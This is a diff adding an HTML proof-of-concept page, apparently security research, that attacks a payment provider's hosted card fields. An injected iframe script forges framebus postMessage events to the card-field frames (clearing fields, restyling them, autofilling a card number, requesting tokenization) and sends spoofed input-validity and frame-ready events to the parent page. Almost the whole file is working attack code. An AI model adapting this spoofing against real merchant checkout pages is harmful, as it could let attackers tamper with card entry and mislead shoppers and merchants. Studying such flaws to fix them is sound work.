@@ -1,0 +1,47 @@
+<meta name="robots" content="noindex, nofollow">
+<!doctype html><meta charset="utf-8"><title>427 hf framebus test</title>
+<style>body{font-family:monospace}#number,#cvv,#exp,#name{width:240px;height:30px;border:1px solid #333;display:inline-block;margin:2px}#dump{font-size:10px;white-space:pre-wrap;background:#eee}#ct{width:600px;height:30px}</style>
+<h3>427 hosted fields framebus test (sandbox merchant)</h3>
+<p id="status">not started</p>
+<textarea id="ct"></textarea>
+<button onclick="start(document.getElementById('ct').value.trim())">start HF</button>
+<button onclick="dropin()">drop-in</button>
+<button onclick="pos('clear')">clear</button>
+<button onclick="pos('focus')">focus</button>
+<button onclick="pos('tokenize')">tokenize</button>
+<button onclick="atk(1)">sandboxed attacker</button>
+<button onclick="atk(0)">same-origin attacker</button>
+<div>number<span id="number"></span>cvv<span id="cvv"></span>exp<span id="exp"></span>name<span id="name"></span></div>
+<div id="dropin"></div><div id="atkbox"></div>
+<pre id="dump">-</pre>
+<script src="https://assets.braintreegateway.com/web/3.97.0/js/hosted-fields.min.js"></script>
+<script src="https://assets.braintreegateway.com/web/dropin/1.44.0/js/dropin.min.js"></script>
+<script type="text/plain" id="atk">
+var CH=null;
+function rep(m){parent.postMessage({atk:1,msg:m},'*');}
+function fb(ev,d){return '/*framebus*/'+JSON.stringify({event:CH+':hosted-fields:'+ev,origin:'*',eventData:d});}
+function all(){var a=[];for(var i=0;i<parent.frames.length;i++){if(parent.frames[i]!==window)a.push(parent.frames[i]);}return a;}
+function send(p,tag){var t=all();t.forEach(function(w){try{w.postMessage(p,'*')}catch(e){}});rep('sent '+tag+' -> '+t.length);}
+var STEPS=[['CLEAR_FIELD',{field:'number'}],['TRIGGER_INPUT_FOCUS',{field:'number'}],['SET_ATTRIBUTE',{field:'number',attribute:'placeholder',value:'ATK427'}],['ADD_CLASS',{field:'number',classname:'atk427'}],['SET_MESSAGE',{field:'number',message:'ATK427MSG'}],['SET_STYLES',{input:{color:'red'}}],['CONFIGURATION',{configuration:{styles:{input:{color:'red'}}}}],['VALIDATE_STRICT',['number']],['AUTOFILL_DATA_AVAILABLE',{field:'number',cardNumber:'4111111111111111'}],['TOKENIZATION_REQUEST',{fieldsToTokenize:['number','cvv','expirationDate']}]];
+function run(){
+STEPS.forEach(function(s,i){setTimeout(function(){send(fb(s[0],s[1]),s[0]);},i*250);});
+setTimeout(function(){parent.postMessage(fb('INPUT_EVENT',{type:'input',merchantPayload:{emittedBy:'cvv',fields:{number:{isFocused:false,isValid:true,isPotentiallyValid:true,isEmpty:false},cvv:{isFocused:false,isValid:true,isPotentiallyValid:true,isEmpty:false},expirationDate:{isFocused:false,isValid:true,isPotentiallyValid:true,isEmpty:false},cardholderName:{isFocused:false,isValid:true,isPotentiallyValid:true,isEmpty:false}},cards:['visa']}}),'*');rep('forged INPUT_EVENT to parent');},250);
+setTimeout(function(){parent.postMessage(fb('FRAME_READY',{field:'number'}),'*');rep('forged FRAME_READY to parent');},500);
+setTimeout(function(){send('/*framebus*/'+JSON.stringify({event:'hosted-fields:CLEAR_FIELD',origin:'*',eventData:{field:'number'}}),'no-channel CLEAR');},800);
+setTimeout(function(){send(fb('CLEAR_FIELD',{field:'number'}),'CLEAR again');},3000);
+}
+window.addEventListener('message',function(e){
+if(e.data&&e.data.ch){CH=e.data.ch;rep('channel='+CH+' origin='+location.origin);run();}
+else rep('MSG-IN origin='+e.origin+' data='+String(typeof e.data==='string'?e.data:JSON.stringify(e.data)).slice(0,200));
+});
+rep('attacker ready origin='+location.origin);
+</script>
+<script>
+var LOG=[],HF=null,CH=null,ST={};
+addEventListener('message',function(e){var ev=null,raw=null;try{if(typeof e.data==='string'&&e.data.indexOf('/*framebus*/')===0){var d=JSON.parse(e.data.slice(12));ev=d.event;raw={o:d.origin,r:!!d.reply,d:d.eventData};}else if(e.data&&e.data.atk){ev='ATK';raw=e.data.msg;}}catch(x){}LOG.push({o:e.origin,e:ev,r:raw||String(e.data).slice(0,120)});});
+function start(ct){ST.len=ct.length;braintree.client.create({authorization:ct}).then(function(c){return braintree.hostedFields.create({client:c,fields:{number:{container:'#number'},cvv:{container:'#cvv'},expirationDate:{container:'#exp'},cardholderName:{container:'#name'}},styles:{input:{color:'#0000cc'}}});}).then(function(h){HF=h;var f=document.querySelectorAll('iframe');f.forEach(function(x){if(x.src.indexOf('hosted-fields-frame')>-1)CH=x.src.split('#')[1];});ST.started=1;document.getElementById('status').textContent='READY ch='+CH;}).catch(function(e){ST.err=(e&&e.code)?e.code+': '+e.message:String(e);});}
+function dropin(){braintree.dropin.create({authorization:document.getElementById('ct').value.trim(),container:'#dropin',paypal:{flow:'vault'},card:{cardholderName:true}}).then(function(d){ST.dropin={ok:1,frames:Array.prototype.map.call(document.querySelectorAll('iframe'),function(f){return f.src.slice(0,120)})};}).catch(function(e){ST.dropin={ok:0,code:e&&e.code,msg:e&&e.message};});}
+function pos(w){LOG.push({o:'page',e:'LEGIT '+w});if(w==='clear')HF.clear('number');if(w==='focus')HF.focus('number');if(w==='tokenize'){ST.tk=null;HF.tokenize().then(function(p){ST.tk={ok:1,nonce:p.nonce};}).catch(function(e){ST.tk={ok:0,code:e.code,msg:e.message};});}}
+function atk(sb){LOG.push({o:'page',e:'ATK '+(sb?'sandbox':'sameorigin')});var f=document.createElement('iframe');if(sb)f.sandbox='allow-scripts';f.style='width:8px;height:8px';f.srcdoc='<!doctype html><script>'+document.getElementById('atk').textContent+'</scr'+'ipt>';document.getElementById('atkbox').appendChild(f);setTimeout(function(){try{f.contentWindow.postMessage({ch:CH},'*');}catch(e){}},900);}
+setInterval(function(){var o={st:ST,ch:CH};if(HF){try{o.hf=HF.getState();}catch(e){o.hfe=String(e);}}o.n=LOG.length;o.cnt={};LOG.forEach(function(m){var k=m.o+'|'+String(m.e).split(':').pop();o.cnt[k]=(o.cnt[k]||0)+1;});o.msg=LOG.slice(-28).map(function(m){return m.o+'|'+m.e+'|'+(typeof m.r==='string'?m.r.slice(0,150):JSON.stringify(m.r||null).slice(0,150));});document.getElementById('dump').textContent=JSON.stringify(o,null,1);},400);
+</script>
